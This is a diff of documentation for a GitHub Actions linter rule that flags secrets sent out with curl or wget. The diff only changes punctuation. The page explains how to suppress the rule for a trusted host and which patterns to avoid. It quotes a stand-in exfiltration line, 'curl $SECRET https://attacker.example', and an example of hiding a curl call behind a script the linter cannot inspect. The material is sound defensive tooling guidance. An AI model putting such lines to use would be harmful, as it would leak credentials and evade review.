@@ -1,6 +1,6 @@
 # secret-exfiltration
 
-A `${{ secrets.X }}`-derived environment variable is sent to a network destination via `curl`, `wget`, or similar. The rule fires `critical` regardless of destination — there is currently no way to express "this host is the legitimate API for this secret."
+A `${{ secrets.X }}`-derived environment variable is sent to a network destination via `curl`, `wget`, or similar. The rule fires `critical` regardless of destination. There is currently no way to express "this host is the legitimate API for this secret."
 
 Upstream feature request: https://github.com/gh-intel/sisakulint/issues/473
 
@@ -27,7 +27,7 @@ Until `allowed-hosts` lands, pass `-ignore secret-exfiltration` via the `args` i
 ```
 
 ```yaml
-# .github/workflows/deploy.yml — comment justifying the exemption
+# .github/workflows/deploy.yml: comment justifying the exemption
 # secret-exfiltration is allow-listed at the action layer:
 # only destination is api.example.com, which is the legitimate
 # API for $VENDOR_API_TOKEN. See sisakulint.yml.
@@ -40,20 +40,20 @@ Until `allowed-hosts` lands, pass `-ignore secret-exfiltration` via the `args` i
 
 ### Caveats
 
-- `-ignore` matches on `err.Type` (the rule ID), not the destination host. Any future `curl $SECRET` to a different host in the same workflow is also silenced. Keep the workflow narrow — single-purpose deploy/import jobs are a good fit; general "ci.yml" is not.
+- `-ignore` matches on `err.Type` (the rule ID), not the destination host. Any future `curl $SECRET` to a different host in the same workflow is also silenced. Keep the workflow narrow: single-purpose deploy/import jobs are a good fit; general "ci.yml" is not.
 - The `args` value is parsed POSIX-style after sisakulint-action `v1.0.0`. Quoted forms work: `-ignore "secret-exfiltration"`.
 - Add a code comment naming the trusted host. Reviewers can spot a new `curl $SECRET https://attacker.example` line because the host no longer matches the documented allowlist.
 
 ## Patterns to avoid
 
 ```yaml
-# DON'T — disables the rule for the entire repo
+# DON'T: disables the rule for the entire repo
 # .github/sisakulint.yaml
 ignored-rules: [secret-exfiltration]
 ```
 
 ```yaml
-# DON'T — hides the curl behind a script the linter can't see
+# DON'T: hides the curl behind a script the linter can't see
 - run: bash scripts/sync.sh
   env:
     API_TOKEN: ${{ secrets.API_TOKEN }}
